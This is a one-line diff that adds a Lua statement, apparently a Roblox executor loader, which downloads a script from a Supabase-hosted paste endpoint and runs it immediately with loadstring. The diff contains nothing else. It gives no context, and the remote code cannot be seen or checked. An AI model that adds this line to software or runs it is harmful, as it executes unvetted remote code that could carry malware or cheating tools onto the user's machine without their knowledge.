@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://msuelcjkfclhrnwuywte.supabase.co/functions/v1/get-paste?id=7a209e85-5757-4874-bf98-275c4f77826c"))()
